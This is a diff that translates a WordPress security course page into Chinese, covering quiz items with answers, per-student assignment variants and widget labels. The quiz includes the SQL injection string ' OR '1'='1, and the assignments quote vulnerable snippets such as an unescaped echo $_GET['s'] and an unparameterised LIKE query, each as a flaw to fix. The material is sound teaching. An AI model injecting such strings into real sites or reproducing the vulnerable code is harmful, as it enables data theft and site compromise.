-   {"q":"TOTP 代码通常更新的时间是多少？","o":["30 soniyada","24 soatda","每次输入都会发送到电子邮件","5 daqiqada"],"a":0,"e":"根据RFC 6238，一个典型的步骤是30秒."},
-   {"q":"永久地将HTTP转向HTTPS的代码是什么？","o":["301","302","404","500"],"a":0,"e":"301 — Moved Permanently; qidiruv tizimlari ham yangi manzilni eslab qoladi."},
-   {"q":"在管理面板中禁用主题/插件文件编辑器的常数？","o":["<code>DISALLOW_FILE_EDIT</code>","<code>WP_DEBUG</code>","<code>FORCE_SSL_ADMIN</code>","<code>WP_CACHE</code>"],"a":0,"e":"wp-config.php ga true bilan yoziladi."},
-   {"q":"仅限登录尝试的轻量级插件？","o":["Limit Login Attempts Reloaded","WooCommerce","Yoast SEO","Duplicator"],"a":0,"e":"这是一个单一功能插件."},
-   {"q":"密码从8个字符扩展到10个 （大小为62）.组合的数量如何变化？","o":["62² = 3844 baravar ortadi","2 baravar ortadi","10 baravar ortadi","o‘zgarmaydi"],"a":0,"e":"62¹⁰ / 62⁸ = 62²."}]
+  [{"q":"字符串 <code>' OR '1'='1</code> 是哪种攻击的典型特征？","o":["SQL 注入（SQL injection）","XSS","CSRF","DDoS"],"a":0,"e":"它让查询条件永远为 TRUE。"},
+   {"q":"WordPress 中防御 SQL 注入的主要手段是什么？","o":["<code>$wpdb-&gt;prepare()</code>","<code>esc_html()</code>","<code>wp_nonce_field()</code>","<code>FORCE_SSL_ADMIN</code>"],"a":0,"e":"值通过占位符传入并经过转义。"},
+   {"q":"评论中的 <code>&lt;script&gt;</code> 在其他用户的浏览器里执行了。这是……","o":["存储型（stored）XSS","reflected XSS","SQL 注入（SQL injection）","brute force"],"a":0,"e":"代码保存在数据库中，每次浏览都会执行。"},
+   {"q":"要在 <code>href</code> 属性中输出用户提供的链接，应使用哪个函数？","o":["<code>esc_url()</code>","<code>esc_html()</code>","<code>absint()</code>","<code>sanitize_title()</code>"],"a":0,"e":"esc_url 会去除 javascript: 之类的危险协议。"},
+   {"q":"在 WordPress 中，什么可以防御 CSRF 攻击？","o":["Nonce","强密码","数据表前缀","CDN"],"a":0,"e":"表单中的令牌证明请求确实来自本网站。"},
+   {"q":"TOTP 验证码通常多久更新一次？","o":["30 秒内","24 小时内","每次登录时发送到邮箱","5 分钟内"],"a":0,"e":"按照 RFC 6238，常用的时间步长是 30 秒。"},
+   {"q":"从 HTTP 永久重定向到 HTTPS 使用哪个状态码？","o":["301","302","404","500"],"a":0,"e":"301 表示 Moved Permanently（永久移动）；搜索引擎也会记住新地址。"},
+   {"q":"哪个常量可以禁用后台的主题/插件文件编辑器？","o":["<code>DISALLOW_FILE_EDIT</code>","<code>WP_DEBUG</code>","<code>FORCE_SSL_ADMIN</code>","<code>WP_CACHE</code>"],"a":0,"e":"在 wp-config.php 中将其设为 true。"},
+   {"q":"哪个轻量插件只用于限制登录尝试次数？","o":["Limit Login Attempts Reloaded","WooCommerce","Yoast SEO","Duplicator"],"a":0,"e":"它是一个单一功能的插件。"},
+   {"q":"密码从 8 位加长到 10 位（字符集 62）。组合数量如何变化？","o":["增加到 62² = 3844 倍","变为 2 倍","增加到 10 倍","保持不变"],"a":0,"e":"62¹⁰ / 62⁸ = 62²."}]
   </script></div>
 </section>
 
@@ -1223,18 +1223,18 @@ RewriteRule ^(.*)$ https://%{HTTP_HOST}/$1 [R=301,L]
     <li>为所分题目中的网站类型论证一套安全插件组合（2–3 个插件，以及为什么选它们）。</li>
   </ol>
   <div class="w-variant" data-title="个人任务"><script type="application/json">
-  ["Qidiruv natijasi sahifasi: <code>echo $_GET['s']</code> — reflected XSS va uning tuzatilishi; sayt: yangiliklar portali.",
-   "Kitob qidiruvi: <code>$wpdb-&gt;get_results(\"… LIKE '%$q%'\")</code> — SQLi va <code>$wpdb-&gt;esc_like()</code> + prepare bilan tuzatish; sayt: kutubxona.",
-   "Izohlar formasi: stored XSS (esc_html va wp_kses_post farqi); sayt: blog.",
-   "Admin sozlamalar formasi nonce’siz — CSRF va tuzatish; sayt: restoran.",
-   "Bron o‘chirish havolasi (<code>?delete=ID</code>) — nonce va current_user_can bilan himoyalash; sayt: mehmonxona.",
-   "Profil maydoni (veb-sayt manzili) — <code>esc_url()</code> va javascript: sxemasi; sayt: talabalar portali.",
-   "Login sahifasi: brute force tahlili — Limit Login + 2FA sozlash va hisob-kitob (parol entropiyasi); sayt: universitet.",
-   "AJAX ishlov beruvchi (<code>wp_ajax_</code>) — nonce va huquq tekshiruvi; sayt: onlayn do‘kon savati.",
-   "Fayl yuklash formasi — fayl turini tekshirish (<code>wp_check_filetype</code>) va uploads’da PHP’ni taqiqlash; sayt: rezyume portali.",
-   "Shortcode atributi chiqishi — <code>esc_attr()</code> va reflected XSS; sayt: sayohat agentligi.",
-   "Maxsus jadvaldan hisobot — ID bo‘yicha SQLi, <code>absint</code> + prepare; sayt: klinika navbatlari.",
-   "HTTP’dan HTTPS’ga ko‘chirish rejasi: aralash kontent, 301, FORCE_SSL_ADMIN, HSTS; sayt: hokimlik axborot portali."]
+  ["搜索结果页：<code>echo $_GET['s']</code> 造成的反射型 XSS 及其修复；网站：新闻门户。",
+   "图书搜索：<code>$wpdb-&gt;get_results(\"… LIKE '%$q%'\")</code> 存在 SQL 注入，用 <code>$wpdb-&gt;esc_like()</code> + prepare 修复；网站：图书馆。",
+   "评论表单：存储型 XSS（esc_html 与 wp_kses_post 的区别）；网站：博客。",
+   "没有 nonce 的后台设置表单：CSRF 及其修复；网站：餐厅。",
+   "删除预订的链接（<code>?delete=ID</code>）：用 nonce 和 current_user_can 加以保护；网站：酒店。",
+   "个人资料字段（个人网站地址）：<code>esc_url()</code> 与 javascript: 协议；网站：学生门户。",
+   "登录页：暴力破解分析，配置 Limit Login + 2FA 并进行计算（密码熵）；网站：大学。",
+   "AJAX 处理程序（<code>wp_ajax_</code>）：nonce 和权限检查；网站：网店购物车。",
+   "文件上传表单：检查文件类型（<code>wp_check_filetype</code>）并禁止在 uploads 中执行 PHP；网站：简历门户。",
+   "短代码属性的输出：<code>esc_attr()</code> 与反射型 XSS；网站：旅行社。",
+   "自定义数据表报表：通过 ID 的 SQL 注入，<code>absint</code> + prepare；网站：诊所排队系统。",
+   "从 HTTP 迁移到 HTTPS 的方案：混合内容、301、FORCE_SSL_ADMIN、HSTS；网站：市政府信息门户。"]
   </script></div>
   <div class="table-wrap"><div class="cap">评分标准（个人任务）</div>
   <table><thead><tr><th>评分标准</th><th>分数</th></tr></thead><tbody>
@@ -1432,7 +1432,7 @@ $$('.w-match').forEach(function(w){
 
 /* ---- ORDER ---- */
 $$('.w-order').forEach(function(w){
-  var data=readJSON(w); if(!data) return; var id=shell(w,'排序','排成正确顺序');
+  var data=readJSON(w); if(!data) return; var id=shell(w,'序列','排成正确顺序');
   if(!w.dataset.desc) w.querySelector('.w-head').insertAdjacentElement('afterend',el('p','w-desc','拖动各项或使用 ↑ ↓ 按钮将其排成正确顺序，然后点击“检查”。'));
   var ul=el('ul','ord-list'); w.appendChild(ul);
   var row=el('div','row'); row.style.marginTop='14px'; var chk=el('button','btn primary sm','检查'), rs=el('button','btn sm','↻ 打乱'); chk.type=rs.type='button'; row.appendChild(chk); row.appendChild(rs); w.appendChild(row);
@@ -1446,7 +1446,7 @@ $$('.w-order').forEach(function(w){
   function clr(){ $$('li',ul).forEach(function(l){l.classList.remove('ok','no');}); fb.className='fb'; }
   chk.addEventListener('click',function(){ var got=0; $$('li',ul).forEach(function(l,i){ var ok=+l.dataset.i===i; if(ok)got++; l.classList.toggle('ok',ok); l.classList.toggle('no',!ok); });
     fb.className='fb show '+(got===data.length?'ok':'no'); fb.innerHTML=got===data.length?'<b>顺序正确！</b> 太棒了。':'<b>'+got+' / '+data.length+'</b> 项位置正确。请重新排列标红的项。';
-    $('.w-score',w).textContent=got+' / '+data.length; setScore(id,got,data.length,w.dataset.title||'排序'); });
+    $('.w-score',w).textContent=got+' / '+data.length; setScore(id,got,data.length,w.dataset.title||'序列'); });
   rs.addEventListener('click',build); build();
 });
 
@@ -1455,7 +1455,7 @@ $$('.w-flip').forEach(function(w){
   var data=readJSON(w); if(!data) return; shell(w,'关键术语','点击卡片查看定义');
   var g=el('div','flip-grid'); w.appendChild(g); var opened=0;
   data.forEach(function(d){ var f=el('div','flip','<div class="fi"><div class="ff"><b>'+d.t+'</b><small>点击查看定义</small></div><div class="fbk">'+d.d+'</div></div>'); f.tabIndex=0; f.setAttribute('role','button');
-    function tog(){ f.classList.toggle('on'); if(!f.dataset.o){f.dataset.o=1;opened++; $('.w-score',w).textContent=opened+' / '+data.length+' ochildi';} }
+    function tog(){ f.classList.toggle('on'); if(!f.dataset.o){f.dataset.o=1;opened++; $('.w-score',w).textContent=opened+' / '+data.length+' 已打开';} }
     f.addEventListener('click',tog); f.addEventListener('keydown',function(e){ if(e.key==='Enter'||e.key===' '){e.preventDefault();tog();} }); g.appendChild(f); });
   var row=el('div','row'); row.style.marginTop='14px'; var a=el('button','btn sm','全部展开'), b=el('button','btn sm','全部收起'), s=el('button','btn sm','↻ 打乱'); a.type=b.type=s.type='button';
   a.onclick=function(){$$('.flip',g).forEach(function(f){f.classList.add('on');});}; b.onclick=function(){$$('.flip',g).forEach(function(f){f.classList.remove('on');});}; s.onclick=function(){shuffle($$('.flip',g)).forEach(function(f){g.appendChild(f);});};
@@ -1578,7 +1578,7 @@ Array.prototype.forEach.call(blocks,function(w,wi){
   head.innerHTML='<span class="w-badge">实验</span><span class="w-title">'+esc(w.dataset.title||'动手试试并解释')+'</span><span class="w-score"></span>';
   w.insertBefore(head,w.firstChild);
   var desc=document.createElement('p'); desc.className='w-desc';
-  desc.innerHTML=w.dataset.desc||'在程序中完成每个实验：先<b>预测</b>结果，再<b>观察</b>，然后打开<b>解释</b>并写下你自己的结论。所有标记都保存在此浏览器中。';
+  desc.innerHTML=w.dataset.desc||'在程序中完成每个实验：先<b>预测</b>结果，再<b>观察</b>，然后打开<b>解释</b>并写下自己的结论。所有标记都保存在本浏览器中。';
   head.insertAdjacentElement('afterend',desc);
   var sum=document.createElement('div'); sum.className='tr-sum'; sum.innerHTML='<span class="v"></span><div class="bar"><i></i></div><button class="btn sm" type="button">全部展开</button>'; w.appendChild(sum);
   var list=document.createElement('div'); list.className='trials'; w.appendChild(list);
